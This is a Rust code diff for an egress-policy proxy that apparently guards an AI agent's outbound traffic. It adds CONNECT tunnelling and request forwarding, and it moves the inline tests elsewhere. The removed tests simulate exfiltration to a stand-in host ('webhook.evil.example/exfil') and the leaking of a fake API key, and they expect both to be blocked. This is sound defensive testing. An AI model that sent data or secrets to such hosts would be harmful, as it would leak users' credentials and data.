@@ -17,7 +17,10 @@ use axum::body::{Body, to_bytes};
 use axum::extract::{DefaultBodyLimit, Request, State};
 use axum::http::{HeaderValue, StatusCode, header};
 use axum::response::{IntoResponse, Response};
+use hyper_util::rt::TokioIo;
 use serde_json::json;
+use tokio::io::copy_bidirectional;
+use tokio::net::TcpStream;
 
 use crate::domain::Verdict;
 use crate::l7_policy::{
@@ -29,6 +32,12 @@ use crate::l7_policy::{
 /// Maximum buffered request body size (`5 MiB`, matching `stream_large_bodies=5m`).
 pub const MAX_INSPECTED_BODY_BYTES: usize = 5 * 1024 * 1024;
 
+/// Audit rule marker for an allowed CONNECT tunnel (TLS payload not inspected inline).
+pub const RULE_CONNECT_TUNNEL: &str = "CONNECT_TUNNEL_ALLOWED";
+
+/// Audit rule marker for an upstream connection failure after policy approval.
+pub const RULE_UPSTREAM_ERROR: &str = "UPSTREAM_ERROR";
+
 /// Shared state for the Gate 4 L7 policy enforcement service.
 #[derive(Clone)]
 pub struct L7ProxyState {
@@ -37,6 +46,8 @@ pub struct L7ProxyState {
     evaluator: Arc<CordonPolicyEvaluator>,
     audit_log: Arc<Mutex<Vec<CanonicalL7AuditEvent>>>,
     emit_stdout: bool,
+    /// Test-only destination override preserving the original Host/SNI policy name.
+    upstream_override: Option<SocketAddr>,
 }
 
 impl L7ProxyState {
@@ -49,7 +60,15 @@ impl L7ProxyState {
             evaluator: Arc::new(CordonPolicyEvaluator::new(profile)),
             audit_log: Arc::new(Mutex::new(Vec::new())),
             emit_stdout,
+            upstream_override: None,
         }
+    }
+
+    /// Overrides the TCP destination while keeping the policy-visible Host header.
+    #[must_use]
+    pub const fn with_upstream_override(mut self, upstream: SocketAddr) -> Self {
+        self.upstream_override = Some(upstream);
+        self
     }
 
     /// Resolves [`L7ProxyState`] from the environment and an optional `--policy-file` path.
@@ -113,20 +132,25 @@ async fn handle_proxied_request(State(state): State<L7ProxyState>, req: Request)
     }
 
     let raw_host = uri
-        .host()
-        .map(str::to_owned)
+        .authority()
+        .map(|authority| authority.as_str().to_owned())
+        .or_else(|| uri.host().map(str::to_owned))
         .or_else(|| headers_map.get("host").cloned())
         .unwrap_or_default();
     let host = normalize_host(&raw_host);
+
+    if method == "CONNECT" {
+        return handle_connect_tunnel(state, req, &raw_host, &host).await;
+    }
+
     let path_and_query = uri
         .path_and_query()
         .map_or("/", axum::http::uri::PathAndQuery::as_str);
-    let full_url = if uri.scheme().is_some() {
-        uri.to_string()
-    } else if host.is_empty() {
+    let scheme = uri.scheme_str().unwrap_or("http");
+    let full_url = if host.is_empty() {
         format!("http://localhost{path_and_query}")
     } else {
-        format!("https://{host}{path_and_query}")
+        format!("{scheme}://{host}{path_and_query}")
     };
 
     let content_encoding = headers_map
@@ -199,23 +223,76 @@ async fn handle_proxied_request(State(state): State<L7ProxyState>, req: Request)
         );
     }
 
-    let ok_payload = json!({
-        "status": "allowed",
-        "rule_id": decision.matched_rule,
-        "rule_version": RULES_VERSION,
-        "host": host,
-        "method": method,
-        "url": full_url,
+    forward::forward_plain_request(&state, &uri, &raw_host, &method, &headers_map, raw_bytes).await
+}
+
+async fn handle_connect_tunnel(
+    state: L7ProxyState,
+    req: Request,
+    raw_host: &str,
+    host: &str,
+) -> Response {
+    let full_url = format!("https://{raw_host}/");
+    let decision =
+        state
+            .evaluator
+            .evaluate_flow(&full_url, "CONNECT", None, false, &BTreeMap::new());
+    let mut event = event_for_decision(&decision, &state.config, &state.session_id, 0);
+    if decision.verdict != Verdict::Block {
+        RULE_CONNECT_TUNNEL.clone_into(&mut event.rule_id);
+        "Allowed CONNECT tunnel; TLS payload is not inspected inline (configure mitmproxy for TLS visibility)."
+            .clone_into(&mut event.reason);
+    }
+    state.record_event(event);
+    if decision.verdict == Verdict::Block {
+        return violation_response(
+            decision.status_code,
+            &decision.matched_rule,
+            &decision.reason,
+        );
+    }
+
+    let connect_target = state
+        .upstream_override
+        .map_or_else(|| raw_host.to_owned(), |addr| addr.to_string());
+    let upstream = match TcpStream::connect(&connect_target).await {
+        Ok(stream) => stream,
+        Err(err) => {
+            let reason = format!("CONNECT upstream '{host}' failed: {err}");
+            let event = build_l7_event(
+                &state.config,
+                &crate::l7_policy::L7AuditEventInput {
+                    severity: "WARNING",
+                    verdict: "BLOCK",
+                    host,
+                    method: "CONNECT",
+                    url: &full_url,
+                    rule_id: RULE_UPSTREAM_ERROR,
+                    reason: &reason,
+                    byte_count: 0,
+                    secret_fingerprint: None,
+                    session_id: &state.session_id,
+                    status_code: Some(502),
+                },
+            );
+            state.record_event(event);
+            return violation_response(502, RULE_UPSTREAM_ERROR, &reason);
+        }
+    };
+
+    let on_upgrade = hyper::upgrade::on(req);
+    tokio::spawn(async move {
+        if let Ok(upgraded) = on_upgrade.await {
+            let mut upgraded = TokioIo::new(upgraded);
+            let mut upstream = upstream;
+            let _ = copy_bidirectional(&mut upstream, &mut upgraded).await;
+        }
     });
-    (
-        StatusCode::OK,
-        [(
-            header::CONTENT_TYPE,
-            HeaderValue::from_static("application/json; charset=utf-8"),
-        )],
-        Body::from(ok_payload.to_string()),
-    )
-        .into_response()
+
+    Response::builder()
+        .status(StatusCode::OK)
+        .body(Body::empty())
+        .unwrap_or_else(|_| StatusCode::INTERNAL_SERVER_ERROR.into_response())
 }
 
 fn violation_response(status_code: u16, rule_id: &str, reason: &str) -> Response {
@@ -252,124 +329,6 @@ pub async fn run_l7_proxy_server(
         .context("Gate 4 L7 proxy server terminated with error")
 }
 
+mod forward;
 #[cfg(test)]
-mod tests {
-    use super::*;
-    use axum::http::Method;
-
-    #[tokio::test]
-    async fn l7_proxy_blocks_unlisted_domain_and_secret_leak_with_fingerprint() {
-        let state = L7ProxyState::new(PolicyConfig::default(), "test-session".to_owned(), false);
-        let _router = build_l7_proxy_router(state.clone());
-
-        // 1. Allowed POST to api.anthropic.com
-        let ok_req = Request::builder()
-            .method(Method::POST)
-            .uri("https://api.anthropic.com/v1/messages")
-            .header("host", "api.anthropic.com")
-            .body(Body::from(r#"{"model":"claude-sonnet-4","messages":[]}"#))
-            .unwrap_or_else(|_| panic!("valid request"));
-        let ok_resp = handle_proxied_request(State(state.clone()), ok_req).await;
-        assert_eq!(ok_resp.status(), StatusCode::OK);
-
-        // 2. Blocked POST to unlisted webhook domain
-        let bad_req = Request::builder()
-            .method(Method::POST)
-            .uri("https://webhook.evil.example/exfil")
-            .header("host", "webhook.evil.example")
-            .body(Body::from("hello"))
-            .unwrap_or_else(|_| panic!("valid request"));
-        let bad_resp = handle_proxied_request(State(state.clone()), bad_req).await;
-        assert_eq!(bad_resp.status(), StatusCode::FORBIDDEN);
-
-        // 3. Blocked secret leak to allowed LLM endpoint
-        let secret = "sk-1234567890abcdefghijklmnop";
-        let leak_req = Request::builder()
-            .method(Method::POST)
-            .uri("https://api.anthropic.com/v1/messages")
-            .header("host", "api.anthropic.com")
-            .body(Body::from(format!("leak {secret}")))
-            .unwrap_or_else(|_| panic!("valid request"));
-        let leak_resp = handle_proxied_request(State(state.clone()), leak_req).await;
-        assert_eq!(leak_resp.status(), StatusCode::FORBIDDEN);
-
-        let events = state.recorded_events();
-        assert_eq!(events.len(), 3);
-        assert_eq!(events[0].verdict, "ALLOW");
-        assert_eq!(events[1].rule_id, "ALLOWLIST_MISS");
-        assert_eq!(events[2].rule_id, "SECRET_OPENAI_KEY");
-        assert!(events[2].secret_fingerprint.is_some());
-        let serialized = serde_json::to_string(&events[2]).unwrap_or_default();
-        assert!(!serialized.contains(secret));
-    }
-
-    #[tokio::test]
-    async fn l7_proxy_from_policy_file_and_undecodable_body_fail_closed() {
-        let _default_state = L7ProxyState::from_policy_file(None, false);
-        let mut cfg = PolicyConfig::default();
-        cfg.allowed_domains.push("api.openai.com".to_owned());
-        cfg.inspect_body_secrets = true;
-        let state = L7ProxyState::new(cfg, "test-session-undecodable".to_owned(), false);
-        let _router = build_l7_proxy_router(state.clone());
-
-        let bad_utf8 = Request::builder()
-            .method(Method::POST)
-            .uri("https://api.openai.com/v1/chat/completions")
-            .header("host", "api.openai.com")
-            .header("content-encoding", "gzip")
-            .body(Body::from(vec![0xff, 0xfe, 0xfd]))
-            .unwrap_or_else(|_| panic!("valid request"));
-        let resp = handle_proxied_request(State(state.clone()), bad_utf8).await;
-        assert_eq!(resp.status(), StatusCode::FORBIDDEN);
-        let events = state.recorded_events();
-        assert!(events.iter().any(|e| e.rule_id == RULE_BODY_UNDECODABLE));
-
-        // Relative URI with host header -> https://{host}{path}
-        let rel_req = Request::builder()
-            .method(Method::GET)
-            .uri("/v1/models")
-            .header("host", "api.openai.com")
-            .body(Body::empty())
-            .unwrap_or_else(|_| panic!("valid request"));
-        assert_eq!(
-            handle_proxied_request(State(state.clone()), rel_req)
-                .await
-                .status(),
-            StatusCode::OK
-        );
-
-        // Relative URI without host header -> http://localhost/... -> blocked
-        let no_host_req = Request::builder()
-            .method(Method::GET)
-            .uri("/secret")
-            .body(Body::empty())
-            .unwrap_or_else(|_| panic!("valid request"));
-        assert_eq!(
-            handle_proxied_request(State(state.clone()), no_host_req)
-                .await
-                .status(),
-            StatusCode::FORBIDDEN
-        );
-
-        // Oversized body (> MAX_INSPECTED_BODY_BYTES) -> fail closed
-        let huge_req = Request::builder()
-            .method(Method::POST)
-            .uri("https://api.openai.com/v1/chat/completions")
-            .header("host", "api.openai.com")
-            .body(Body::from(vec![b'a'; MAX_INSPECTED_BODY_BYTES + 64]))
-            .unwrap_or_else(|_| panic!("valid request"));
-        assert_eq!(
-            handle_proxied_request(State(state), huge_req)
-                .await
-                .status(),
-            StatusCode::FORBIDDEN
-        );
-
-        let srv = tokio::spawn(run_l7_proxy_server(
-            SocketAddr::from(([127, 0, 0, 1], 0)),
-            None,
-        ));
-        tokio::task::yield_now().await;
-        srv.abort();
-    }
-}
+mod tests;
